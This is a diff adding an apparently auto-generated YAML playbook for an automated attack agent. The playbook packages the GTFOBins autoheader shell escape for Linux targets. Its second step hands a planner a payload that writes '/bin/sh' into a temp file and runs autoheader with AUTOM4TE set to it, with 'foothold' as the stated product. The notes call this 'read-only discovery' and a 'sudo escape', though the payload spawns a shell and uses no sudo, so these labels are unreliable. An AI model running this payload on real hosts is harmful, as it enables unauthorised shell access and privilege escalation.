@@ -1,0 +1,31 @@
+id: gtfobins-autoheader-sudo
+match:
+  goal_type: [post, exploit]
+  asset_type: [service, host]
+  prior_state:
+    - target-authorization-confirmed
+    - os-linux
+notes: "GTFOBins autoheader sudo escape on authorized {host}. Read-only discovery."
+steps:
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        command -v autoheader; ls -l $(command -v autoheader) 2>/dev/null
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    params:
+      handoff: planner
+      payload: "echo '/bin/sh 1>&0' >/path/to/temp-file\nchmod +x /path/to/temp-file\ntouch configure.ac\nAUTOM4TE=/path/to/temp-file autoheader"
+      inverse: 'shell-only, no persistent changes'
+      objective: 'Authorize autoheader sudo escape on {host}.'
+    needs_llm: true
+    timeout_seconds: 1
+noise: 3
+entry: code-exec
+produces: [foothold]
+reversible: true
+preconditions: [target-authorization-confirmed, os-linux]
+# Auto-generated from GTFOBins on 2026-12-13
